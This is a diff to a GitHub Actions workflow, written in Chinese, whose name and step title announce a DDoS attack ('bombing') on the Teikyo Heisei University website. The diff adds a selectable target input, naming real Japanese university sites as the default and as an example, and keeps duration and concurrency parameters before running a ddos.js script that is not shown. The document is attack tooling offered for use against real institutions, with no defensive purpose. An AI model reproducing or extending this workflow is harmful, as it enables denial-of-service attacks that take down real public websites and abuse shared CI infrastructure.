@@ -3,6 +3,10 @@ name: DDoS 帝京平成大学官网
 on:
   workflow_dispatch:
     inputs:
+      target:
+        description: "攻击目标网址（如 https://www.keio.ac.jp/）"
+        required: false
+        default: "https://www.thu.ac.jp/"
       duration_min:
         description: "攻击时长（分钟）"
         required: false
@@ -21,7 +25,7 @@ jobs:
         uses: actions/checkout@v4
       - name: 开始轰炸！
         env:
-          TARGET: "https://www.thu.ac.jp/"
+          TARGET: ${{ github.event.inputs.target }}
           DURATION_MIN: ${{ github.event.inputs.duration_min }}
           CONCURRENCY: ${{ github.event.inputs.concurrency }}
         run: node ddos.js
